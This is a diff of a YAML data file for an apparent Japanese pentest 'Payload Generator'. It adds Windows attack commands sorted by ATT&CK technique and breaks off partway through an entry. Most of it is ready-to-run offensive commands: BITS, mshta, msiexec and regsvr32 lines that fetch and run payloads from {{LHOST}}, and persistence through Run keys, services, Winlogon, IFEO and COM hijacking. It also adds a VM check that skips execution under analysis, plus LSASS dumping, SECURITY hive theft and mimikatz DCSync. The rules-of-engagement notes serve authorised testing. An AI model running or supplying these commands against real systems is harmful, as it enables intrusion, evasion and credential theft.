@@ -1,13 +1,15 @@
 # Payload Generator v0.4.0 — 表示payloadコマンド類（表示データ正本・実コマンド見本・Windows専用）
 # 正データ: src/data/payload-commands.yaml（表示内容の編集元）
 # 参照データ: src/data/attack-catalog.json（技法ID・英語名・日本語名の照合元）
-# 収録: 18フェーズのうち見本あり15フェーズ（3〜17） / 107エントリ / 210見本
+# 収録: 18フェーズのうち見本あり15フェーズ（3〜17） / 126エントリ / 260見本
 # ビルド: python3 tools/package.py（dist/site/index.html を生成・検証）
 # 形式: YAML (PyYAML 6.0.1 の SafeLoader で参照・requirements.txt に記載)
 # 技法の表示名は attack-catalog.json の名称を優先し、ja名はカタログから ID で参照する。
 # technique_name は attack-catalog.json の Enterprise 英語名と完全一致させる（ビルドで検証）。
 # ラベル接頭辞: 【高リスク】重大な影響・検知対象、【要管理者】管理者権限前提、【非推奨】旧式・高検知、【ROE必須】事前承認必須、
 #   【要確認】環境・バージョン・ツール依存で未確認。フェーズ17 Impactは注記のみでコマンド例を載せない。
+
+
 
 
 
@@ -261,15 +263,27 @@ entries:
         label: 【高リスク】ローカルユーザー追加（対話入力）
         text: net user backuser * /add
   - phase: 6
+    technique: T1197
+    technique_name: BITS Jobs
+    samples:
+      - type: cmd
+        id: 06-08
+        label: 【高リスク】BITSジョブで実行を予約
+        text: cmd.exe /c "bitsadmin.exe /create ProductSync & bitsadmin.exe /addfile ProductSync http://{{LHOST}}:{{LPORT}}/product.exe C:\Windows\Temp\product.exe & bitsadmin.exe /setnotifycmdline ProductSync C:\Windows\Temp\product.exe NULL & bitsadmin.exe /resume ProductSync"
+      - type: note
+        id: 06-09
+        label: 【ROE必須】BITSジョブの仕組みと削除
+        text: BITSジョブはユーザー権限で作成でき、ジョブ情報はBITSデータベースに保存され再起動後も最大90日間保持される。通知コマンドはダウンロード完了時やエラー時に実行されるため、検証ではジョブ名・URL・通知先を記録する。終了後は bitsadmin /complete ProductSync または /reset でジョブを削除し、保存されたファイルを消去する。
+  - phase: 6
     technique: T1505.003
     technique_name: Web Shell
     samples:
       - type: note
-        id: 06-08
+        id: 06-10
         label: 【高リスク】Web Shell配置の前提と検知
         text: Web ShellはIIS/ASP.NET、PHP、Javaサーバーなど対象構成の実行権限と書き込み可能パスを確認し、ROEで許可された検証環境に限定する。ファイル名・ハッシュ・配置時刻と削除手順を事前に記録し、WebログとEDRの検知を確認する。検証後は作成したファイルと関連プロセスを残さず削除する。
       - type: cmd
-        id: 06-09
+        id: 06-11
         label: 【要確認】IISルートの新規スクリプト確認
         text: powershell.exe -nop -c "Get-ChildItem C:\inetpub\wwwroot\* -Recurse -Include *.aspx,*.asp,*.php,*.jsp | Sort-Object LastWriteTime -Descending | Select-Object -First 20 FullName,LastWriteTime"
   - phase: 6
@@ -277,15 +291,15 @@ entries:
     technique_name: Windows Service
     samples:
       - type: cmd
-        id: 06-10
+        id: 06-12
         label: 【高リスク】サービス新規作成（要管理者）
         text: sc create ProductSync binPath= "C:\Windows\Temp\product.exe" start= auto
       - type: cmd
-        id: 06-11
+        id: 06-13
         label: サービス開始
         text: sc start ProductSync
       - type: cmd
-        id: 06-12
+        id: 06-14
         label: 【高リスク】作成済みサービスの設定変更
         text: sc config ProductSync binPath= "C:\Windows\Temp\product.exe"
   - phase: 6
@@ -293,7 +307,7 @@ entries:
     technique_name: Windows Management Instrumentation Event Subscription
     samples:
       - type: note
-        id: 06-13
+        id: 06-15
         label: 【高リスク】WMIイベント永続化
         text: 'WMI永続化はroot\subscriptionへ__EventFilter（トリガー）、CommandLineEventConsumer（実行）、__FilterToConsumerBinding（関連付け）を登録する。Windows PowerShell 5.1での例:
 
@@ -309,11 +323,11 @@ entries:
     technique_name: Accessibility Features
     samples:
       - type: note
-        id: 06-14
+        id: 06-16
         label: 【高リスク】アクセシビリティ機能の差替え
         text: sethc.exe・utilman.exe・osk.exe・magnify.exe等のアクセシビリティ機能を、管理者権限でバックアップ後に差し替えるかIFEOでデバッガーを登録し、ログオン画面からの実行を検証する。誤設定で復旧が困難になるため、対象ホスト・時間帯・復元手順をROEで明記し、検証後は即時に元へ戻す。
       - type: cmd
-        id: 06-15
+        id: 06-17
         label: utilmanのIFEO登録確認
         text: reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\utilman.exe"
   - phase: 6
@@ -321,7 +335,7 @@ entries:
     technique_name: AppCert DLLs
     samples:
       - type: cmd
-        id: 06-16
+        id: 06-18
         label: 【高リスク】AppCertDLLsへDLL登録
         text: reg add "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\AppCertDLLs" /v product /d "C:\Windows\Temp\product.dll" /f
   - phase: 6
@@ -329,35 +343,71 @@ entries:
     technique_name: Image File Execution Options Injection
     samples:
       - type: cmd
-        id: 06-17
+        id: 06-19
         label: 【高リスク】IFEOでsethcにデバッガー登録
         text: reg add "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe" /v Debugger /d "C:\Windows\Temp\product.exe" /f
+  - phase: 6
+    technique: T1546.013
+    technique_name: PowerShell Profile
+    samples:
+      - type: cmd
+        id: 06-20
+        label: 【高リスク】PowerShellプロファイルへ追記
+        text: powershell.exe -nop -c "New-Item -ItemType Directory -Force -Path (Split-Path $PROFILE) | Out-Null; Add-Content -Path $PROFILE -Value 'Start-Process C:\Windows\Temp\product.exe'"
+      - type: note
+        id: 06-21
+        label: PowerShellプロファイル永続化の前提
+        text: PowerShellプロファイルは通常 %USERPROFILE%\Documents\WindowsPowerShell\profile.ps1 などに置かれ、PowerShell起動時に読み込まれる。-NoProfile 指定時は読み込まれないため、検証では対象ユーザーとプロファイルパスを確認し、既存内容をバックアップして検証後に追記行を削除する。
+  - phase: 6
+    technique: T1546.015
+    technique_name: Component Object Model Hijacking
+    samples:
+      - type: cmd
+        id: 06-22
+        label: 【高リスク】COM CLSIDハイジャック登録（置換必須）
+        text: reg add "HKCU\Software\Classes\CLSID\<CLSID>\InprocServer32" /ve /d "C:\Windows\Temp\product.dll" /f
+      - type: note
+        id: 06-23
+        label: COMハイジャック検証の前提
+        text: COMハイジャックは、対象プロセスが読み込むCLSIDのInprocServer32をHKCU側で上書きし、正規DLLの代わりに任意DLLを読み込ませる。HKCU\Software\Classes\CLSIDの既存キーとプロセス起動時の読み込みを確認し、検証後は作成したキーを削除して元の動作を確認する。
   - phase: 6
     technique: T1547.001
     technique_name: Registry Run Keys / Startup Folder
     samples:
       - type: cmd
-        id: 06-18
+        id: 06-24
         label: HKCU Run登録
         text: reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v ProductSync /t REG_SZ /d "C:\Windows\Temp\product.exe" /f
       - type: cmd
-        id: 06-19
+        id: 06-25
         label: 【高リスク】HKLM Runキー登録（要管理者）
         text: reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /v ProductSync /t REG_SZ /d "C:\Windows\Temp\product.exe" /f
       - type: cmd
-        id: 06-20
+        id: 06-26
         label: RunOnce登録
         text: reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce" /v ProductSync /t REG_SZ /d "C:\Windows\Temp\product.exe" /f
       - type: cmd
-        id: 06-21
+        id: 06-27
         label: スタートアップフォルダへ配置
         text: copy /y "%TEMP%\product.exe" "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\"
+  - phase: 6
+    technique: T1547.004
+    technique_name: Winlogon Helper DLL
+    samples:
+      - type: cmd
+        id: 06-28
+        label: 【高リスク】Winlogon Userinitへ追記（要管理者）
+        text: reg add "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Userinit /t REG_SZ /d "C:\Windows\system32\userinit.exe,C:\Windows\Temp\product.exe" /f
+      - type: note
+        id: 06-29
+        label: 【ROE必須】Winlogonヘルパー改変の前提
+        text: WinlogonのUserinitやShellの値はログオン時に実行され、改変を誤るとログオン不能になる。検証前に現在値をreg queryで記録し、Userinitは末尾カンマ区切りで追記、検証後は元の値へ即時復元する。OS更新で既定値が変わるため値の確認を必須とする。
   - phase: 6
     technique: T1547.009
     technique_name: Shortcut Modification
     samples:
       - type: note
-        id: 06-22
+        id: 06-30
         label: 既存.lnkのリンク先差し替え
         text: '既存のショートカット（.lnk）のTargetPathを実行ファイルへ変更する。例: $s=New-Object -ComObject WScript.Shell; $l=$s.CreateShortcut(''C:\Users\Public\Desktop\app.lnk''); $l.TargetPath=''C:\Windows\Temp\product.exe''; $l.Save()。利用者の起動時に実行されるため、検証後は元のTargetPathへ戻す。'
   - phase: 7
@@ -415,7 +465,7 @@ entries:
       - type: cmd
         id: 07-10
         label: VM判別で実行を抑止
-        text: powershell.exe -nop -c "if ((Get-CimInstance Win32_ComputerSystem).Manufacturer -match 'VMware|VirtualBox|innotek|QEMU|Xen') { exit } else { Start-Process ([IO.Path]::GetTempPath()+'product.exe') }"
+        text: powershell.exe -nop -c "$c=Get-CimInstance Win32_ComputerSystem; if ($c.Manufacturer -match 'VMware|VirtualBox|innotek|QEMU|Xen|Microsoft' -or $c.Model -match 'Virtual Machine|KVM') { exit } else { Start-Process ([IO.Path]::GetTempPath()+'product.exe') }"
       - type: cmd
         id: 07-11
         label: BIOSベンダー取得（CIM）
@@ -433,15 +483,31 @@ entries:
         label: 非表示ウィンドウで実行
         text: powershell.exe -nop -w hidden -c "Start-Process -FilePath ([IO.Path]::GetTempPath()+'product.exe') -WindowStyle Hidden"
   - phase: 7
+    technique: T1564.004
+    technique_name: NTFS File Attributes
+    samples:
+      - type: cmd
+        id: 07-14
+        label: 【高リスク】代替データストリームへ格納
+        text: cmd.exe /c "type C:\Windows\Temp\product.exe > C:\Windows\Temp\readme.txt:product.exe"
+      - type: cmd
+        id: 07-15
+        label: 代替データストリームの一覧確認
+        text: dir /r C:\Windows\Temp\readme.txt
+      - type: note
+        id: 07-16
+        label: 代替データストリームの扱いと削除
+        text: NTFSの代替データストリーム（ADS）は通常のdirでは表示されず、dir /rやGet-Item -Stream *で確認できる。ファイル本体とストリームは別データとして保持されるため、検証後は元ファイルごと削除するか、Remove-Item -Streamで対象ストリームを削除する。
+  - phase: 7
     technique: T1574.007
     technique_name: Path Interception by PATH Environment Variable
     samples:
       - type: cmd
-        id: 07-14
+        id: 07-17
         label: PATH環境変数の確認
         text: cmd /c echo %PATH%
       - type: note
-        id: 07-15
+        id: 07-18
         label: 書き込み可能PATHへの配置手順
         text: 'PATH上にユーザーが書き込めるディレクトリがある場合、そのディレクトリへ正規ツールと同名の実行ファイルを配置し、起動時に先に解決させる。例: C:\Tools がPATHに含まれ正規のwhoami.exeより先に解決される場合、copy /y "%TEMP%\product.exe" "C:\Tools\whoami.exe"。既定ではC:\Windows\TempはPATHに含まれない。検証後は配置ファイルを削除する。'
   - phase: 8
@@ -507,7 +573,7 @@ entries:
       - type: cmd
         id: 08-11
         label: IWRでダウンロード
-        text: powershell.exe -NoProfile -c "Invoke-WebRequest http://{{LHOST}}:{{LPORT}}/product.exe -OutFile ([IO.Path]::GetTempPath()+'product.exe')"
+        text: powershell.exe -NoProfile -c "Invoke-WebRequest -UseBasicParsing http://{{LHOST}}:{{LPORT}}/product.exe -OutFile ([IO.Path]::GetTempPath()+'product.exe')"
       - type: cmd
         id: 08-12
         label: WebClientでダウンロード
@@ -564,18 +630,34 @@ entries:
         id: 09-01
         label: SOCKSプロキシ／ポートフォワード
         text: 'C2ピボット用のSOCKSプロキシ（例: ローカル待受1080番から内部ネットワークへ転送）を設定する。待受ポート・認証・転送経路を記録し、検証後は停止する。'
+      - type: cmd
+        id: 09-02
+        label: SSH動的SOCKSプロキシ（-D）
+        text: ssh.exe -N -D 1080 -p {{RPORT}} {{USER}}@{{RHOST}}
+      - type: cmd
+        id: 09-03
+        label: 【要管理者】netsh portproxyで転送設定
+        text: netsh.exe interface portproxy add v4tov4 listenaddress=127.0.0.1 listenport=8080 connectaddress={{RHOST}} connectport=80
+      - type: cmd
+        id: 09-04
+        label: netsh portproxy転送設定の削除
+        text: netsh.exe interface portproxy delete v4tov4 listenaddress=127.0.0.1 listenport=8080
   - phase: 9
     technique: T1572
     technique_name: Protocol Tunneling
     samples:
       - type: cmd
-        id: 09-02
+        id: 09-05
         label: SSHローカルポートフォワード
         text: ssh.exe -N -L 8080:127.0.0.1:80 {{USER}}@{{RHOST}}
       - type: note
-        id: 09-03
+        id: 09-06
         label: 【要確認】トンネリング手段の選定と前提
         text: SSH・Chisel・DNS・ICMPなどによるトンネリングは、利用可能なアウトバウンドポートとプロキシ、宛先制限、検知ルールを確認する。踏み台ホストの管理者権限と中継先への到達性が前提で、許可された経路と時間帯に限定する。検証後はトンネルと関連プロセスを停止する。
+      - type: cmd
+        id: 09-07
+        label: SSHリモートポートフォワード
+        text: ssh.exe -N -R 8080:127.0.0.1:80 -p {{RPORT}} {{USER}}@{{RHOST}}
   - phase: 10
     technique: T1012
     technique_name: Query Registry
@@ -585,15 +667,27 @@ entries:
         label: Runキーをreg queryで確認
         text: reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run"
   - phase: 10
+    technique: T1016
+    technique_name: System Network Configuration Discovery
+    samples:
+      - type: cmd
+        id: 10-02
+        label: ipconfigでネットワーク設定確認
+        text: ipconfig /all
+      - type: cmd
+        id: 10-03
+        label: route printでルーティング確認
+        text: route print
+  - phase: 10
     technique: T1018
     technique_name: Remote System Discovery
     samples:
       - type: cmd
-        id: 10-02
+        id: 10-04
         label: 近隣ホストをGet-NetNeighborで列挙
         text: powershell.exe -nop -c "Get-NetNeighbor -AddressFamily IPv4 | Select-Object IPAddress,LinkLayerAddress,State"
       - type: note
-        id: 10-03
+        id: 10-05
         label: リモートシステム探索の観点
         text: ARP/NDテーブル、DNS、ADのコンピューターオブジェクト、管理共有の応答から到達可能なホストを整理する。広範囲のスキャンはIDS/IPSで検知されるため、許可されたセグメントとレートに限定し、探索結果と実行時刻を記録する。
   - phase: 10
@@ -601,27 +695,39 @@ entries:
     technique_name: System Owner/User Discovery
     samples:
       - type: cmd
-        id: 10-04
+        id: 10-06
         label: whoamiで現在のユーザーと特権確認
         text: whoami /all
       - type: cmd
-        id: 10-05
+        id: 10-07
         label: ログオン中ユーザーの一覧
         text: query user
+  - phase: 10
+    technique: T1046
+    technique_name: Network Service Discovery
+    samples:
+      - type: cmd
+        id: 10-08
+        label: 【要確認】複数ポートの疎通確認
+        text: powershell.exe -nop -c "445,139,3389,5985 | ForEach-Object { $r=Test-NetConnection -ComputerName {{RHOST}} -Port $_ -WarningAction SilentlyContinue; [pscustomobject]@{Port=$_; Open=$r.TcpTestSucceeded} }"
+      - type: note
+        id: 10-09
+        label: ネットワークサービス探索の前提
+        text: ポートスキャンやサービス探索は対象範囲・ポート・レートをROEで限定し、IDS/IPSやファイアウォールの検知対象になることを事前に確認する。許可されたセグメントの代表ポートから開始し、開放ポートとバナーから次段の検証を決める。検証後はアクセスログと検知状況を記録する。
   - phase: 10
     technique: T1049
     technique_name: System Network Connections Discovery
     samples:
       - type: cmd
-        id: 10-06
+        id: 10-10
         label: netstatで接続一覧
         text: netstat -an
       - type: cmd
-        id: 10-07
+        id: 10-11
         label: Get-NetTCPConnectionで接続確認
         text: powershell.exe -nop -c "Get-NetTCPConnection | Where-Object State -eq 'Established' | Select-Object LocalAddress,LocalPort,RemoteAddress,RemotePort"
       - type: cmd
-        id: 10-08
+        id: 10-12
         label: arpでARPテーブル確認
         text: arp -a
   - phase: 10
@@ -629,11 +735,11 @@ entries:
     technique_name: Process Discovery
     samples:
       - type: cmd
-        id: 10-09
+        id: 10-13
         label: tasklistでプロセス一覧
         text: tasklist
       - type: cmd
-        id: 10-10
+        id: 10-14
         label: Get-Processでプロセス一覧
         text: powershell.exe -nop -c "Get-Process | Select-Object Name,Id"
   - phase: 10
@@ -641,11 +747,11 @@ entries:
     technique_name: Domain Groups
     samples:
       - type: cmd
-        id: 10-11
+        id: 10-15
         label: ドメイングループ一覧
         text: net group /domain
       - type: note
-        id: 10-12
+        id: 10-16
         label: ドメイングループ探索の前提
         text: ドメイン参加ホストと認証済みドメインアカウントが必要で、net group /domainはDCへの問い合わせを行う。RSATのGet-ADGroupやLDAPクエリではグループ種別・メンバー数・入れ子関係も取得できる。収集したグループ情報は権限整理に使い、認証情報は保存しない。
   - phase: 10
@@ -653,27 +759,31 @@ entries:
     technique_name: System Information Discovery
     samples:
       - type: cmd
-        id: 10-13
+        id: 10-17
         label: systeminfo（ファイル保存）
         text: systeminfo > %TEMP%\si.txt
       - type: cmd
-        id: 10-14
+        id: 10-18
         label: OS情報をCIMで取得
         text: powershell.exe -nop -c "Get-CimInstance Win32_OperatingSystem | Select-Object Caption,Version,BuildNumber"
       - type: cmd
-        id: 10-15
+        id: 10-19
         label: Get-ComputerInfoで詳細取得
         text: powershell.exe -nop -c "Get-ComputerInfo | Select-Object OsName,OsVersion,OsHardwareFamily"
+      - type: cmd
+        id: 10-20
+        label: 適用済み更新プログラムの確認
+        text: powershell.exe -nop -c "Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 10 HotFixID,InstalledOn"
   - phase: 10
     technique: T1083
     technique_name: File and Directory Discovery
     samples:
       - type: cmd
-        id: 10-16
+        id: 10-21
         label: dirでユーザーディレクトリ一覧
         text: dir /s /b C:\Users
       - type: cmd
-        id: 10-17
+        id: 10-22
         label: Get-ChildItemで再帰一覧
         text: powershell.exe -nop -c "Get-ChildItem C:\Users -Recurse -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName"
   - phase: 10
@@ -681,15 +791,15 @@ entries:
     technique_name: Account Discovery
     samples:
       - type: cmd
-        id: 10-18
+        id: 10-23
         label: ローカルアカウント一覧
         text: net user
       - type: cmd
-        id: 10-19
+        id: 10-24
         label: ローカル管理者グループ一覧
         text: net localgroup administrators
       - type: cmd
-        id: 10-20
+        id: 10-25
         label: ドメイン管理者グループ確認（ドメイン前提）
         text: net group "Domain Admins" /domain
   - phase: 10
@@ -697,45 +807,121 @@ entries:
     technique_name: Domain Account
     samples:
       - type: cmd
-        id: 10-21
+        id: 10-26
         label: ドメインユーザー一覧
         text: net user /domain
       - type: cmd
-        id: 10-22
+        id: 10-27
         label: 【要確認】ドメインアカウント属性の取得
         text: powershell.exe -nop -c "Get-ADUser -Filter * -Properties LockedOut,LastLogonDate | Select-Object SamAccountName,LockedOut,LastLogonDate"
+  - phase: 10
+    technique: T1124
+    technique_name: System Time Discovery
+    samples:
+      - type: cmd
+        id: 10-28
+        label: システム時刻とタイムゾーン確認
+        text: powershell.exe -nop -c "Get-Date -Format o; Get-TimeZone | Select-Object Id,DisplayName"
   - phase: 10
     technique: T1135
     technique_name: Network Share Discovery
     samples:
       - type: cmd
-        id: 10-23
+        id: 10-29
         label: ローカル共有の一覧
         text: net share
       - type: cmd
-        id: 10-24
+        id: 10-30
         label: リモートホストの共有一覧
         text: net view \\{{RHOST}}
+  - phase: 10
+    technique: T1201
+    technique_name: Password Policy Discovery
+    samples:
+      - type: cmd
+        id: 10-31
+        label: ローカルのパスワードポリシー確認
+        text: net accounts
+      - type: cmd
+        id: 10-32
+        label: ドメインのパスワードポリシー確認
+        text: net accounts /domain
+      - type: note
+        id: 10-33
+        label: パスワードポリシー探索の観点
+        text: ロックアウト閾値・観測ウィンドウ・パスワード最小長と履歴を確認し、総当たりやスプレー検証の可否を判断する。ドメインの既定ポリシーとFine-Grained Password Policyでは結果が異なるため、対象ドメインとアカウントをROEで限定し、閾値を超える試行は行わない。
   - phase: 10
     technique: T1217
     technique_name: Browser Information Discovery
     samples:
       - type: cmd
-        id: 10-25
+        id: 10-34
         label: ブラウザー履歴・保存ファイルの探索
         text: powershell.exe -nop -c "Get-ChildItem \"$env:LOCALAPPDATA\Google\Chrome\User Data\" -Recurse -Include History,Bookmarks,'Login Data' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName"
+      - type: cmd
+        id: 10-35
+        label: Edgeの履歴・保存ファイル探索
+        text: powershell.exe -nop -c "Get-ChildItem \"$env:LOCALAPPDATA\Microsoft\Edge\User Data\" -Recurse -Include History,Bookmarks,'Login Data' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName"
+      - type: cmd
+        id: 10-36
+        label: Firefoxのプロファイルと保存ファイル探索
+        text: powershell.exe -nop -c "Get-ChildItem \"$env:APPDATA\Mozilla\Firefox\Profiles\" -Recurse -Include logins.json,key4.db,cookies.sqlite,places.sqlite -ErrorAction SilentlyContinue | Select-Object FullName,Length"
   - phase: 10
     technique: T1482
     technique_name: Domain Trust Discovery
     samples:
       - type: cmd
-        id: 10-26
+        id: 10-37
         label: ドメイントラスト一覧をnltestで確認
         text: nltest /domain_trusts
       - type: cmd
-        id: 10-27
+        id: 10-38
         label: 【要確認】ADトラスト情報の取得
         text: powershell.exe -nop -c "Get-ADTrust -Filter * | Select-Object Name,Direction,TrustType"
+  - phase: 10
+    technique: T1518.001
+    technique_name: Security Software Discovery
+    samples:
+      - type: cmd
+        id: 10-39
+        label: SecurityCenter2で導入AV製品を確認
+        text: powershell.exe -nop -c "Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntiVirusProduct | Select-Object displayName,productState"
+      - type: cmd
+        id: 10-40
+        label: Defenderの有効状態を確認
+        text: powershell.exe -nop -c "Get-MpComputerStatus | Select-Object AntivirusEnabled,RealTimeProtectionEnabled,AMServiceEnabled"
+      - type: cmd
+        id: 10-41
+        label: 【要管理者】Defenderの除外設定を確認
+        text: powershell.exe -nop -c "Get-MpPreference | Select-Object ExclusionPath,ExclusionProcess,ExclusionExtension"
+      - type: note
+        id: 10-42
+        label: セキュリティ製品探索の観点
+        text: SecurityCenter2は登録されたAV製品のみを返し、EDR・Sysmon・ファイアウォール製品は含まれない。プロセス・サービス・ドライバー・イベントログから検知製品とバージョンを確認し、Defenderの除外設定は権限により取得可否が異なる。検証では検知製品の有無を記録し、製品の無効化や改変は行わない。
+  - phase: 10
+    technique: T1615
+    technique_name: Group Policy Discovery
+    samples:
+      - type: cmd
+        id: 10-43
+        label: gpresultで適用GPOを確認
+        text: gpresult /r
+      - type: note
+        id: 10-44
+        label: グループポリシー探索の観点
+        text: gpresult /rはユーザーとコンピューターに適用されたGPOの要約を表示する。詳細は gpresult /z やRSATのGet-GPOで確認でき、SYSVOLのGPO設定からパスワードポリシー・スクリプト・ソフトウェア配布・権限設定を把握できる。ドメイン参加と認証情報が必要で、取得結果は内部情報として扱う。
+  - phase: 10
+    technique: T1654
+    technique_name: Log Enumeration
+    samples:
+      - type: cmd
+        id: 10-45
+        label: イベントログチャネルの一覧確認
+        text: wevtutil el
+      - type: note
+        id: 10-46
+        label: 監査ログ設定の確認観点
+        text: イベントログの有効状態や監査ポリシーは検知可否の判断に使う。wevtutil elでチャネルを確認し、auditpol /get /category:*で監査サブカテゴリの有効化、PowerShellのScriptBlockLogging・ModuleLogging・Transcriptionの設定を確認する。ログの消去や監査設定の変更は行わない。
   - phase: 11
     technique: T1068
     technique_name: Exploitation for Privilege Escalation
@@ -919,7 +1105,7 @@ entries:
       - type: cmd
         id: 12-10
         label: MSBuildでプロジェクトを実行
-        text: msbuild.exe C:\Windows\Temp\product.proj
+        text: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe C:\Windows\Temp\product.proj
   - phase: 12
     technique: T1202
     technique_name: Indirect Command Execution
@@ -933,19 +1119,27 @@ entries:
         label: 【要確認】pcalua経由の実行
         text: pcalua.exeはProgram Compatibility Assistantの旧コンポーネントで、環境により存在しない（標準はSystem32配下）。存在確認後、pcalua.exe -a %TEMP%\product.exe で起動を試す。Windows 10/11では機能更新で挙動が変わるため要検証。
   - phase: 12
+    technique: T1218.003
+    technique_name: CMSTP
+    samples:
+      - type: cmd
+        id: 12-13
+        label: 【非推奨】CMSTPでINFをサイレント実行
+        text: cmstp.exe /ni /s C:\Windows\Temp\product.inf
+  - phase: 12
     technique: T1218.004
     technique_name: InstallUtil
     samples:
       - type: cmd
-        id: 12-13
+        id: 12-14
         label: InstallUtilで.NETアセンブリを実行
-        text: InstallUtil.exe %TEMP%\product.exe
+        text: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe %TEMP%\product.exe
   - phase: 12
     technique: T1218.005
     technique_name: Mshta
     samples:
       - type: cmd
-        id: 12-14
+        id: 12-15
         label: 【非推奨】mshtaでリモートHTAを実行
         text: mshta.exe http://{{LHOST}}:{{LPORT}}/page.hta
   - phase: 12
@@ -953,15 +1147,35 @@ entries:
     technique_name: Msiexec
     samples:
       - type: cmd
-        id: 12-15
+        id: 12-16
         label: msiexecでリモートMSIを実行
         text: msiexec.exe /quiet /qn /i http://{{LHOST}}:{{LPORT}}/product.msi
+  - phase: 12
+    technique: T1218.008
+    technique_name: Odbcconf
+    samples:
+      - type: cmd
+        id: 12-17
+        label: 【非推奨】OdbcconfでDLLを登録
+        text: odbcconf.exe /S /A {REGSVR "C:\Windows\Temp\product.dll"}
+  - phase: 12
+    technique: T1218.009
+    technique_name: Regsvcs/Regasm
+    samples:
+      - type: cmd
+        id: 12-18
+        label: 【非推奨】Regasmで.NET DLLを登録
+        text: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe C:\Windows\Temp\product.dll
+      - type: cmd
+        id: 12-19
+        label: 【非推奨】Regsvcsで.NET DLLを登録
+        text: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regsvcs.exe C:\Windows\Temp\product.dll
   - phase: 12
     technique: T1218.010
     technique_name: Regsvr32
     samples:
       - type: cmd
-        id: 12-16
+        id: 12-20
         label: 【非推奨】regsvr32 Squiblydoo
         text: regsvr32.exe /s /n /u /i:http://{{LHOST}}:{{LPORT}}/task.sct scrobj.dll
   - phase: 12
@@ -969,9 +1183,9 @@ entries:
     technique_name: Rundll32
     samples:
       - type: cmd
-        id: 12-17
+        id: 12-21
         label: 【非推奨】rundll32でJavaScript実行
-        text: rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";new ActiveXObject("WScript.Shell").Run("cmd.exe /c %TEMP%\\product.exe")
+        text: rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();new ActiveXObject("WScript.Shell").Run("cmd.exe /c %TEMP%\\product.exe")
   - phase: 13
     technique: T1003.001
     technique_name: LSASS Memory
@@ -983,7 +1197,7 @@ entries:
       - type: cmd
         id: 13-02
         label: 【高リスク】procdumpでLSASSダンプ
-        text: procdump.exe -ma lsass.exe C:\Temp\lsass.dmp
+        text: procdump.exe -accepteula -ma lsass.exe C:\Temp\lsass.dmp
       - type: note
         id: 13-03
         label: 【ROE必須】LSASSダンプの前提と取扱い
@@ -1019,17 +1233,37 @@ entries:
 
           vssadmin delete shadows /shadow={ID} /quiet
 
-          影コピーIDはlist shadowsの結果に置き換える。検証後はコピーと影コピーを削除する。'
+          シャドウコピーIDはlist shadowsの結果に置き換える。検証後はコピーとシャドウコピーを削除する。'
+  - phase: 13
+    technique: T1003.004
+    technique_name: LSA Secrets
+    samples:
+      - type: cmd
+        id: 13-07
+        label: 【高リスク】SECURITYハイブを保存
+        text: reg save HKLM\SECURITY C:\Temp\security.hive /y
+      - type: note
+        id: 13-08
+        label: 【ROE必須】LSAシークレットの前提と削除
+        text: LSAシークレットはHKLM\SECURITY\Policy\Secretsに保存され、サービスアカウントや自動ログオンの資格情報を含む場合がある。SECURITYハイブはSYSTEMハイブと組み合わせてオフライン解析し、取得ファイルは資格情報を含むため暗号化保管して検証後に削除する。SECURITYハイブの取得にはSYSTEM権限が必要な環境がある。対象ホストと保管場所をROEで限定する。
+  - phase: 13
+    technique: T1003.005
+    technique_name: Cached Domain Credentials
+    samples:
+      - type: note
+        id: 13-09
+        label: 【要確認】キャッシュ済みドメイン資格情報の取得
+        text: キャッシュ済みドメイン資格情報はSECURITYハイブのCacheに保存され、オフライン解析でDCC2ハッシュを確認できる。対象ホストが最近ログオンしたドメインアカウントに限られ、SYSTEMハイブとSECURITYハイブの取得にはSYSTEM権限が必要な環境がある。取得データは資格情報を含むため暗号化保管し、検証後は速やかに削除する。
   - phase: 13
     technique: T1003.006
     technique_name: DCSync
     samples:
       - type: cmd
-        id: 13-07
+        id: 13-10
         label: 【高リスク】mimikatzでDCSync実行
         text: mimikatz.exe "lsadump::dcsync /domain:{{DOMAIN}} /user:{{USER}}"
       - type: note
-        id: 13-08
+        id: 13-11
         label: 【ROE必須】DCSyncの前提と影響
         text: DCSyncはDRS（Directory Replication Service）のレプリケーション権限が必要で、Domain Admin等またはGetNCChanges権限を委任されたアカウントが対象になる。DCの負荷と認証ログ（4662等）への影響を確認し、ROEで対象ドメインとアカウントを限定する。取得したハッシュは暗号化保管し、検証後は速やかに削除する。
   - phase: 13
@@ -1037,23 +1271,35 @@ entries:
     technique_name: Credentials In Files
     samples:
       - type: cmd
-        id: 13-09
+        id: 13-12
         label: 【要確認】Web設定ファイルのパスワード検索
         text: findstr /s /i /m "password" C:\inetpub\wwwroot\*.config
       - type: note
-        id: 13-10
+        id: 13-13
         label: 【高リスク】ファイル内資格情報の探索
         text: 構成ファイル・スクリプト・展開パッケージ・unattend.xml等に平文のパスワードや接続文字列が残っている場合がある。探索範囲をROEで許可されたディレクトリに限定し、見つけた資格情報はテキストへ転記せず、検証後に変更と棚卸しを推奨する。
+  - phase: 13
+    technique: T1552.002
+    technique_name: Credentials in Registry
+    samples:
+      - type: cmd
+        id: 13-14
+        label: 【要確認】自動ログオンの平文パスワード確認
+        text: reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+      - type: note
+        id: 13-15
+        label: レジストリ内資格情報の探索観点
